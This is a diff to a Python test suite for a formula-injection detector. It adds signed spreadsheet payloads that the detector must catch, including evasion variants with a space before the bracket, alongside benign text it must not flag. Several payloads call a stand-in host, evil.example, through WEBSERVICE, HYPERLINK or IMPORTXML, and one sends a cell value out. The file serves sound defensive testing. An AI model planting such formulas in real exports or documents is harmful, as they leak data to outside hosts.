@@ -78,6 +78,13 @@ class TestFormulaInjection:
             '| +0&"\\|"&WEBSERVICE("http://evil.example/?d="&A1) |',
             '+0&"|"&WEBSERVICE("http://evil.example/?d="&A1)',
             '+1 + HYPERLINK("http://evil.example")',
+            # A space before the bracket of a function that reaches outside.
+            '+HYPERLINK ("http://evil.example","x")',
+            '| -webservice  ("http://evil.example") |',
+            '| @IMPORTXML ("http://evil.example","//a") |',
+            '+1+_xlfn.WEBSERVICE ("http://evil.example")',
+            '+IF (1,HYPERLINK ("http://evil.example"))',
+            '+IF (1; WEBSERVICE("http://evil.example"))',
         ],
     )
     def test_detects_signed_payloads(self, text):
@@ -98,6 +105,10 @@ class TestFormulaInjection:
             "| -status | Warning! |",
             "| -foo | a != b |",
             "@alice please check parse_args() before merging",
+            "@alice foo (bar)",
+            "| -count (old) | +sum (all) |",
+            "| -5ms | HYPERLINK (docs) |",
+            "@alice the HYPERLINK (docs) are stale",
             "| Latency | -5ms | see parse() |",
             # A call in a later cell of the row is not part of the signed cell.
             "| Latency | -5ms | see git-log(1) |",
